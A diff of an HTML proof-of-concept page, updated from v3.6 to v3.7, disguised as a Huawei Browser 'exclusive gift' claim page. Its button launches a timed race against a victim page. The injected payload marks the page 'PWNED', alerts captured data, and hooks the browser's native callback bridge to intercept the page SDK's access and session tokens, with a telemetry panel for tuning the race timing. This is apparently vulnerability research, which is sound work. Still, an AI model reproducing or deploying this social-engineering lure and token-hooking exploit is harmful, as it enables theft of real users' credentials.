@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>华为浏览器专属礼遇 v3.6</title>
+<title>华为浏览器专属礼遇 v3.7</title>
 <style>
 body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f5}
 .btn{display:inline-block;padding:14px 40px;background:#c7000b;color:#fff;border-radius:24px;
@@ -16,31 +16,31 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 </style>
 </head>
 <body>
-<div id="ver">POC v3.6</div>
+<div id="ver">POC v3.7</div>
 <h3>华为浏览器专属礼遇已到账</h3>
 <p><button class="btn" id="get">立即领取</button></p>
-<div id="st">引擎待命（v3.6：链梯+探针自续+实时遥测）</div>
-<div id="tm">遥测：暂无数据（点击后此处实时显示fire/retry计数）</div>
+<div id="st">引擎待命（v3.7：0-600ms密集链梯+延迟导航+实时遥测）</div>
+<div id="tm">遥测：暂无数据（点击后此处实时显示fire/retry计数与nav时刻）</div>
 
 <script>
 'use strict';
 
 /* ================================================================
- * hub_feeds v3.6 = v3.5 + 引擎遥测面板
- *   race页每次fire/RETRY落地写localStorage('p3eng')（github同源），
- *   本页400ms轮询实时显示——race文档死掉后计数留底可事后判读。
- *   断链定位：fires=0→链未起跑(C<300ms)；retries=0→fallback从未落
- *   race文档；retries>0无WIN→自续断在dispatch/落地；fires=16→C冷。
+ * hub_feeds v3.7 = v3.6遥测 + v3.7引擎配套
+ *   race页v3.7：链梯0,100,…,600ms密集（应对缓存热C≈100ms——v3.6
+ *   fires=0根因）+victim导航延至700ms+每发唯一URL防dedup。
+ *   本页400ms轮询p3eng（github同源localStorage）实时显示，
+ *   race文档死掉后计数留底可事后判读。
  *   payload（WIN/RETRY）与race_feeds.html逐字节一致（改需同步）
  * ================================================================ */
 
-var RACE_URL = new URL('./race_feeds.html?v=36', location.href).href;
+var RACE_URL = new URL('./race_feeds.html?v=37', location.href).href;
 
 /* 胜出分支：PROBE3b —— 与race_feeds.html逐字节一致 */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.6' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.7' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -66,7 +66,7 @@ function WIN_PAYLOAD() {
   }
   /* 阶段1：立即弹框（同步不可杀） */
   document.title = 'P3-PWNED@' + location.host;
-  try { alert('[H-016 P3-WIN v3.6] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.7] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
   try {
     if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
@@ -114,7 +114,7 @@ function WIN_PAYLOAD() {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.6] ' + dump);
+      alert('[H-016 P3-RESULT v3.7] ' + dump);
     } catch (e) { }
   }, 1500);
 }
@@ -152,9 +152,9 @@ function readTm() {
     var e = JSON.parse(localStorage.getItem('p3eng') || 'null');
     if (e && typeof e.fires === 'number') {
       tm.textContent = '遥测 fires=' + (e.fires || 0) + ' retries=' + (e.retries || 0) +
+        ' tnav=' + (typeof e.tnav === 'number' ? e.tnav + 'ms' : '?') +
         ' ts=' + (e.ts || []).join(',') + 'ms\n' +
-        '判读: fires=0→链未起跑(C<300ms或JS未执行); retries=0→fallback从未落race文档; ' +
-        'retries>0无WIN→自续断在dispatch/落地; fires=16→race文档活满4.6s(C冷)';
+        '判读: fires=0→链未起跑(文档死过早); ts末值+tnav对比→C时刻; retries>0无WIN→自续断在dispatch/落地';
     }
   } catch (e) { }
 }
@@ -169,7 +169,7 @@ document.getElementById('get').addEventListener('click', function () {
     try { w.location = RACE_URL; } catch (e) { w = window.open(RACE_URL, '_blank'); }
   }
   if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
-  st.textContent = 'v3.6引擎已武装：16发链梯+探针自续，遥测面板实时刷新（下方）';
+  st.textContent = 'v3.7引擎已武装：0-600ms密集链梯+700ms导航，遥测面板实时刷新（下方）';
 });
 </script>
 </body>
